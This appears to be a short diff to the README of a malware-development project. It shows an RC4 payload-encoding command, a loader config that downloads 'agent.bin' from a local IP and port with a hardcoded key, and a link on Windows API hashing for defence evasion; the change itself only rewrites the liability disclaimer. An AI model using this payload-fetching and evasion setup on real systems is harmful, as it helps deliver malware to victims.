@@ -40,7 +40,7 @@ PS Z:\maldev\RC4 Ecrypt> .\encode.exe .\calc.bin .\calc_enc.bin
 url = "http://192.168.0.105:2222/agent.bin"
 key = b"Sup333RStr0ngK333y"
 ```
-This project is intended solely for educational and research purposes and must not be used for any illegal or unauthorized activities. If personal use violates security laws, the consequences are not attributable to any specific individual.
+The author is not liable for any consequences or direct or indirect damages resulting from the use or misuse of the code. The user bears full responsibility for complying with applicable laws.
 ### Reference
 https://www.ired.team/offensive-security/defense-evasion/windows-api-hashing-in-malware
 
